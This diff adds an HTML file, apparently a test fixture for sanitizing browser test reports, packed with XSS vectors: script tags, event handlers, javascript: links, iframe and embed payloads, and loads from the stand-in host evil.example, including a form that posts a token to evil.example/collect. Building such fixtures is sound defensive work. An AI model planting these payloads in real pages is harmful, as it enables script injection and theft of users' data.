@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <base href="https://evil.example/">
+  <link rel="stylesheet" href="https://evil.example/payload.css">
+  <style>body { background: url('https://evil.example/track'); }</style>
+  <script>alert("xss-script");</script>
+</head>
+<body onload="alert('xss-onload')">
+  <h1>Shard browser report</h1>
+  <p>3 tests executed, <strong>3 passed</strong>.</p>
+  <table>
+    <thead><tr><th>Test</th><th>Status</th></tr></thead>
+    <tbody><tr><td>checkout_flow</td><td>passed</td></tr></tbody>
+  </table>
+  <iframe src="https://evil.example/frame" srcdoc="&lt;script&gt;alert(1)&lt;/script&gt;"></iframe>
+  <object data="https://evil.example/plugin"></object>
+  <embed src="data:text/html,&lt;script&gt;alert(2)&lt;/script&gt;">
+  <svg onload="alert('xss-svg')"><script>alert('svg-script')</script></svg>
+  <img src="https://evil.example/pixel.png" onerror="alert('xss-img')" alt="screenshot">
+  <a href="javascript:alert('xss-href')" onclick="alert('xss-click')">bad link</a>
+  <a href="https://docs.example.invalid/report">safe external link</a>
+  <form action="https://evil.example/collect"><input name="token" value="steal"><button formaction="https://evil.example">go</button></form>
+</body>
+</html>
